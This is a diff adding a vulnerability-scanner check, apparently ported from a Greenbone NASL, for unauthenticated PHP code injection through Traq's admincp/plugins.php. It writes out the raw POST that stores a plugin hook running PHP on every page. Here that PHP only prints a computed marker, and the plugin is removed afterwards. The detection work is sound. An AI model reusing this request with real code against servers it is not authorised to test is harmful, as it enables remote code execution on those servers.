@@ -1,0 +1,124 @@
+# Traq — unauthenticated PHP code injection through admincp/plugins.php (new plugin hook)
+#
+# admincp/plugins.php?newhook stores the code of a new plugin hook without checking that the caller is logged
+# in, and the stored code runs on every page (template_footer hook).
+#
+# Detection (QoD 97, intrusive: a plugin is created, then removed by the check): under /traq, /phptraq,
+# /bugtracker and the web root, index.php must contain "Powered by Traq"; then
+# POST <dir>/admincp/plugins.php?newhook with plugin_id=<random>&title=1&execorder=0&hook=template_footer and
+# code=print"NOCTIS".(A*B);die; (A, B random), GET <dir>/index.php must return NOCTIS<A*B>, and
+# GET <dir>/admincp/plugins.php?remove&plugin=<random> deletes the plugin again (always sent once the
+# application was recognised, as the NASL does after a hit). Only a server that runs the stored PHP computes
+# the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_traq_50961.nasl (GPL-2.0-only); same requests. Deviation (benign
+# proof): the NASL stores phpinfo() and matches its output; this feed stores a print of a computed marker,
+# and the removal request is also sent when the injection did not work.
+uid: 486b6d1e-9dd7-4e73-a38a-4de6bf9d474b
+name: "Traq admincp/plugins.php unauthenticated PHP code injection"
+description: |
+  The plugin editor of Traq (admincp/plugins.php) accepts a new plugin hook without requiring a login, and
+  the code of the hook runs on every page. A request can therefore store and run arbitrary PHP code.
+
+  This check recognises Traq, stores a plugin whose code prints the product of two random numbers, loads
+  the home page and reports the issue when the page holds the product, which only a server running the stored
+  code can compute. The test plugin is deleted by a follow-up request.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [traq, code-injection, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_traq_50961.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/50961"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let pid = rand_int(100000, 999999);
+      let body = "plugin_id=" + pid + "&title=1&execorder=0&hook=template_footer&code=print\"NOCTIS\".(" + a + "*" + b + ");die;";
+      #{ want: "NOCTIS" + (a * b), pid: "" + pid, body: body, len: body.len() }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/traq", "/phptraq", "/bugtracker", ""]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: gate
+    action: script
+    store_as: g
+    code: |
+      #{ ok: page.status == 200 && type_of(page.body) == "string" && stridx(page.body, "Powered by Traq") >= 0 }
+
+  - id: new-hook
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/admincp/plugins.php?newhook HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{sc.len}}\r\nConnection: close\r\n\r\n{{sc.body}}"
+    timeout_secs: 10
+    condition: "g.ok"
+    store_as: posted
+
+  - id: run-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "g.ok"
+    store_as: run
+
+  - id: cleanup
+    action: http_request
+    method: GET
+    path: "{{dir}}/admincp/plugins.php?remove&plugin={{sc.pid}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "g.ok"
+    store_as: removed
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: g.ok && run.status == 200 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Traq admincp/plugins.php unauthenticated PHP code injection"
+        description: "A request to admincp/plugins.php stored a plugin hook without any login, and the home page then returned the product of two random numbers computed by the stored code: arbitrary PHP can be stored and run by anyone. The test plugin was removed by a follow-up request."
+        remediation: "Upgrade Traq to a release that requires authentication for the plugin editor, or remove the application, and check the plugin list for leftover entries."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/admincp/plugins.php?newhook stored plugin {{sc.pid}}, and GET {{dir}}/index.php returned {{sc.want}}"
+      stop: true
